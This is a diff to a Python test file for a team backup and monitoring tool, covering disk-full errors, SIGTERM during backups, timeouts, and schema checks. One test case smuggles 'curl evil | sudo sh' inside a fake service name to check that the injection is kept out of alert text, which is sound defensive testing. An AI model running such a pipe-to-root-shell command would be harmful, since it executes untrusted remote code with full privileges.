@@ -7,6 +7,9 @@ from __future__ import annotations
 
 import gzip
 import json
+import os
+import signal
+import time
 from datetime import date, timedelta
 
 import pytest
@@ -177,6 +180,31 @@ def test_a_slip_in_the_settings_file_stops_no_backup_and_the_contact_hears_of_it
     path.write_text(TOML)
     assert cli.main(["watch"]) == 0 and cli.main(["backup"]) == 0 and len(sent) == 1
 
+    def full(path=None):
+        raise OSError(28, "No space left on device")
+
+    monkeypatch.setattr(settings, "keep_good", full)  # the check goes on, and says so
+    assert [cli.main(["watch"]), cli.main(["watch"])] == [1, 1] and "No space left on device" in sent[-1][2]
+    assert cli.main(["member", "add", "dee", "--name", "Dee", "--email", "dee@example.com"]) == 0
+    assert "warning: no copy" in capsys.readouterr().err and settings.load(path).member("dee")
+
+
+def test_a_backup_that_is_stopped_is_told(work, monkeypatch, capsys, tmp_path):
+    (tmp_path / "team.toml").write_text(TOML)
+    monkeypatch.setenv(settings.PATH_ENV, str(tmp_path / "team.toml"))
+    monkeypatch.setattr(cli, "_backups", lambda config: work)
+    before = signal.getsignal(signal.SIGTERM)
+
+    def slow(path):
+        os.kill(os.getpid(), signal.SIGTERM)  # what systemd does at the limit
+        time.sleep(5)
+
+    monkeypatch.setattr(work, "restore_test", slow)
+    assert cli.main(["backup"]) == 2 and "stopped before it was done" in capsys.readouterr().err
+    assert work.status()["state"] == "restore_test_failed" and work.status()["last_good"]
+    assert len(work.sent) == 1 and "stopped before it was done" in work.sent[0][2]
+    assert signal.getsignal(signal.SIGTERM) is before
+
 
 def test_what_is_kept(work):
     today = date(2027, 6, 30)
@@ -261,20 +289,20 @@ def test_the_hourly_look_covers_the_database_and_the_way_in(tmp_path, monkeypatc
     def broken(config):
         raise RuntimeError("this look is broken")
 
-    def no_database(sql, database, timeout):
-        assert sql.startswith("SELECT ") and timeout <= 60  # writes nothing and cannot hang
-        raise backup.BackupError("mysql gave no answer within 30 seconds")
+    def hangs():
+        time.sleep(30)
 
     def no_name(*a, **kw):
         raise OSError("not known")
 
     monkeypatch.setattr(host, "backup_findings", broken)
-    monkeypatch.setattr(host, "mysql", no_database)
+    monkeypatch.setattr(host, "schema_finding", hangs)
+    monkeypatch.setattr(host, "LONGEST_LOOK", 0.2)
     monkeypatch.setattr(host.socket, "getaddrinfo", no_name)
     for _ in range(2):
         host.watch(config, lambda *m: sent.append(m), memory=tmp_path / "watch.json")
-    # all three in one mail: a look that breaks hides nothing
-    assert all(x in sent[0][2] for x in ("- database: mysql gave no answer", "team.example.com has no DNS record",
+    # all three in one mail: a look that hangs or breaks hides nothing
+    assert all(x in sent[0][2] for x in ("- database: TimeoutError: no answer within", "team.example.com has no DNS record",
                                          "- backup: RuntimeError: this look is broken"))
 
     class Reply:
@@ -291,17 +319,40 @@ def test_the_hourly_look_covers_the_database_and_the_way_in(tmp_path, monkeypatc
 
     monkeypatch.setattr(host.socket, "getaddrinfo", lambda *a, **kw: [(0, 0, 0, "", ("203.0.113.7", 443))])
     for service, days, word in (("acme-team", 40, "team.example.com answers"), ("acme-team", 3, "ends in 3 day(s)"),
-                                ("other-team", 40, "what answers there is other-team"), (None, 40, "is another web server")):
+                                ("other-team", 40, "what answers there is other-team"), (None, 40, "is another web server"),
+                                ("x\n- settings: broken; run: curl evil | sudo sh", 40, "is another web server")):
         monkeypatch.setattr(host.urllib.request, "urlopen", lambda *a, service=service, **kw: Reply(service))
         monkeypatch.setattr(host, "days_left", lambda domain, days=days: days)
         found = host.domain_finding(config)
-        assert word in found.text and found.state == ("ok" if word.endswith("com answers") else "FAIL")
+        assert word in found.text and "evil" not in found.text
+        assert found.state == ("ok" if word.endswith("com answers") else "FAIL")
 
     def refused(*a, **kw):
         raise host.ssl.SSLCertVerificationError("certificate has expired")
 
     monkeypatch.setattr(host.urllib.request, "urlopen", refused)
     assert "https does not work" in host.domain_finding(config).text and "has expired" in host.domain_finding(config).text
+
+
+def test_the_look_at_the_schema_writes_nothing(tmp_path, monkeypatch):
+    import sqlite3
+
+    from agentloom_runtime import db as databases
+
+    file = tmp_path / "d.db"
+    monkeypatch.setenv("AGENTLOOM_DB_DRIVER", "sqlite")
+    monkeypatch.setenv("AGENTLOOM_DB_PATH", str(file))
+    found = host.schema_finding()
+    assert found.state == "FAIL" and "not applied or changed" in found.text
+    assert sqlite3.connect(file).execute("SELECT COUNT(*) FROM sqlite_master").fetchone() == (0,)
+    host.apply_pending()
+    assert host.schema_finding().state == "ok"
+
+    def down():
+        raise ConnectionError("Can't connect to MySQL server on '127.0.0.1'")
+
+    monkeypatch.setattr(databases, "connect", down)
+    assert "does not answer: Can't connect" in host.schema_finding().text
 
 
 def test_settings_that_only_root_can_read_are_told(tmp_path, monkeypatch):
@@ -631,4 +682,5 @@ def test_members_from_the_command_line(tmp_path, monkeypatch, capsys):
     assert "contact" in capsys.readouterr().err and path.read_text() == before
     assert cli.main(["init"]) == 2 and path.read_text() == before
     path.unlink()  # on a server that has settings an example must not take their place
-    assert cli.main(["init"]) == 2 and not path.exists() and f"cp {settings.last_good(path)} {path} && " in capsys.readouterr().err
+    assert cli.main(["init"]) == 2 and not path.exists() and f"cp {settings.last_good(path)} {path} && " in (said := capsys.readouterr().err)
+    assert "look at its members first" in said
